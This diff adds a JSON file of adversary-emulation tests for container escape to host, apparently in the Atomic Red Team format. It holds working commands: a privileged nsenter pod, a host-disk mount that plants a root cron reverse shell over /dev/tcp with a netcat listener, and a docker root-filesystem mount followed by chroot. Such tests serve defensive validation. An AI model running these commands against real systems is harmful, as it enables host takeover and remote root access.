@@ -1,0 +1,25 @@
+{
+  "ID": "T1611",
+  "Title": "Escape to Host",
+  "Description": "Adversaries break out of a container's isolation boundary to gain code execution and privileges on the underlying host system, leveraging misconfigurations such as host namespace mapping, privileged mode, or insecure volume mounts.",
+  "atomic_tests": [
+    {
+      "title": "Deploy container using nsenter container escape",
+      "auto_generated_guid": "0b2f9520-a17a-4671-9dba-3bd034099fff",
+      "description": "Launches a privileged pod with the host PID namespace mapped in and uses nsenter to escape into the host's mount namespace.",
+      "command": "kubectl --context kind-atomic-cluster run atomic-nsenter-escape-pod --restart=Never -ti --rm --image alpine --overrides '{\"spec\":{\"hostPID\": true, \"containers\":[{\"name\":\"1\",\"image\":\"alpine\",\"command\":[\"nsenter\",\"--mount=/proc/1/ns/mnt\",\"--\",\"/bin/bash\"],\"stdin\": true,\"tty\":true,\"securityContext\":{\"privileged\":true}}]}}'\n"
+    },
+    {
+      "title": "Mount host filesystem to escape privileged Docker container",
+      "auto_generated_guid": "6c499943-b098-4bc6-8d38-0956fc182984",
+      "description": "Mounts the host disk device from within a privileged container and writes a cron job to the host's crontab directory that launches a reverse shell as root.",
+      "command": "if [ ! -d #{mount_point} ]; then mkdir #{mount_point} ; mount #{mount_device} #{mount_point}; fi\necho -n \"* * * * * root /bin/bash -c '/bin/bash -c echo \\\"\\\"; echo \\\"hello from host! \" > #{mount_point}#{cron_path}/#{cron_filename}\necho -n \"$\" >> #{mount_point}#{cron_path}/#{cron_filename}\necho -n \"(hostname) \" >> #{mount_point}#{cron_path}/#{cron_filename}\necho -n \"$\" >> #{mount_point}#{cron_path}/#{cron_filename}\necho \"(id)\\\" >& /dev/tcp/#{listen_address}/#{listen_port} 0>&1'\" >> #{mount_point}#{cron_path}/#{cron_filename}\nnetcat -l -p #{listen_port} 2>&1\n"
+    },
+    {
+      "title": "Privilege Escalation via Docker Volume Mapping",
+      "auto_generated_guid": "39fab1bc-fcb9-406f-bc2e-fe03e42ff0e4",
+      "description": "Runs a Docker container with the host root filesystem mounted and uses chroot to operate as root on the host.",
+      "command": "echo \"Current user: #{username}\"\nsudo -u docker_user sh -c \"sudo docker run -v /:/mnt --rm --name t1611_privesc -it alpine chroot /mnt id\"\n"
+    }
+  ]
+}
